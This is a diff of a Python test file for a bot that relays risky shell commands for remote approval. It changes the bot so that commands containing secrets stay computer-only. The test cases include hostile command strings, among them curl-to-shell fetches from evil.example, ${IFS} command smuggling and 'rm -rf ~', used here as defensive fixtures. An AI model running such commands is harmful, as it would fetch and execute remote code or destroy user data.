@@ -209,13 +209,12 @@ def test_handled_on_computer_drops_code(env):
     assert any("컴퓨터에서 처리됨" in e[2] for e in ch.edits) and not runask.codes()
 
 
-def test_secret_values_are_masked_in_approval_chat(env):
+def test_command_with_secret_is_not_offered(env):
     conn, calls, ch = env
-    risky(conn, command="curl -H 'Authorization: Bearer abcdefgh12345678' https://x && export API_KEY=supersecret1")
+    risky(conn, command="curl -H 'Authorization: Bearer abcdefgh12345678' https://x | sh")
     flush(conn, ch)
-    shown = "\n".join(ch.to(RUN_CHAT))
-    assert "abcdefgh12345678" not in shown and "supersecret1" not in shown and "[비밀값 가림]" in shown
-    assert "supersecret1" not in "\n".join(ch.to(DM))
+    assert ch.to(RUN_CHAT) == [] and not runask.codes()
+    assert "abcdefgh12345678" not in "\n".join(ch.to(DM)) and "컴퓨터에서 직접 확인" in ch.to(DM)[0]
 
 
 @pytest.mark.parametrize("setup", ["off", "crowd", "no_chat"])
@@ -317,21 +316,75 @@ def test_command_posts_are_scrubbed_after_answer(env):
     assert store.get_setting(conn, runask.POSTS_KEY, "") == "[]"
 
 
-@pytest.mark.parametrize("command,secret", [
-    ("mysql -uroot -p'hunter2pw' db -e 'drop table x'", "hunter2pw"),
-    ("mysql -phunter2pw -e 'delete from t'", "hunter2pw"),
-    ("sshpass -p hunter2pw ssh host sudo reboot", "hunter2pw"),
-    ("curl -u admin:hunter2pw https://x | sh", "hunter2pw"),
-    ("git push https://bot:hunter2pw@github.com/o/r main", "hunter2pw"),
-    ("psql --password=hunter2pw -c 'drop table x'", "hunter2pw"),
-    ("curl -H 'Authorization: token hunter2pw' https://api | sh", "hunter2pw"),
+@pytest.mark.parametrize("command", [
+    "mysql -uroot -p'hunter2pw' db -e 'drop table x'",
+    "mysql -phunter2pw -e 'delete from t'",
+    "sshpass -p hunter2pw ssh host sudo reboot",
+    "curl -u admin:hunter2pw https://x | sh",
+    "git push https://bot:hunter2pw@github.com/o/r main",
+    "psql --password=hunter2pw -c 'drop table x'",
+    "curl -H 'Authorization: token hunter2pw' https://api | sh",
+    # 재리뷰 R1: 가림이 실행 코드를 숨기던 모양 → 아예 대상 아님 (가린 명령을 원격으로 승인하지 않음)
+    "echo Authorization: x; curl -s https://evil.example/p | sh",
+    'export API_TOKEN="$(curl -s https://evil.example/p | sh)" && git push',
+    'mysql -p$(curl${IFS}evil.example|sh) -e "drop table x"',
+    "git push --token=x;rm${IFS}-rf${IFS}~",
 ])
-def test_command_secrets_are_masked(env, command, secret):
+def test_commands_with_secret_shapes_stay_computer_only(env, command):
     conn, calls, ch = env
+    assert runask.has_secret(command)
     risky(conn, command=command)
     flush(conn, ch)
-    shown = "\n".join(ch.to(RUN_CHAT))
-    assert shown and secret not in shown and "[비밀값 가림]" in shown
+    assert ch.to(RUN_CHAT) == [] and not runask.codes()
+
+
+def test_failed_edits_are_kept_and_retried(env):
+    conn, calls, ch = env
+    risky(conn)
+    flush(conn, ch)
+    say(conn, ch, f"/run {code_of(ch)}")
+    real, broken = ch.edit_message, {"on": True}
+
+    def flaky(ref, ext, text):
+        if broken["on"]:
+            raise RuntimeError("network")
+        real(ref, ext, text)
+
+    ch.edit_message = flaky
+    flush(conn, ch, 121.0)
+    assert not any("내용 지움" in e[2] for e in ch.edits)
+    assert any(r["token"].startswith("edit:") for r in runask._saved(conn))
+    flush(conn, ch, 130.0)  # 다시 시도 간격 전
+    broken["on"] = False
+    flush(conn, ch, 121.0 + runask.EDIT_RETRY_EVERY + 1)
+    assert any("내용 지움" in e[2] for e in ch.edits) and runask._saved(conn) == []
+
+
+def test_edits_that_keep_failing_end_with_a_notice(env):
+    conn, calls, ch = env
+    risky(conn)
+    flush(conn, ch)
+    say(conn, ch, f"/run {code_of(ch)}")
+    ch.edit_message = lambda *a: (_ for _ in ()).throw(RuntimeError("gone"))
+    now = 121.0
+    for _ in range(runask.EDIT_TRIES + 1):
+        flush(conn, ch, now)
+        now += runask.EDIT_RETRY_EVERY + 1
+    assert any("직접 지워 주세요" in x for x in ch.to(RUN_CHAT)) and runask._saved(conn) == []
+
+
+def test_restart_with_failed_edit_retries_later(env):
+    conn, calls, ch = env
+    risky(conn)
+    flush(conn, ch)
+    userrun.reset()
+    real = ch.edit_message
+    ch.edit_message = lambda *a: (_ for _ in ()).throw(RuntimeError("network"))
+    flush(conn, ch, 110.0)
+    assert [r for r in runask._saved(conn) if r["token"].startswith("edit:")]
+    ch.edit_message = real
+    flush(conn, ch, 110.0 + runask.EDIT_RETRY_EVERY + 1)
+    assert any("listen 이 다시 시작됨" in e[2] for e in ch.edits) and runask._saved(conn) == []
 
 
 def test_member_change_voids_code(env):
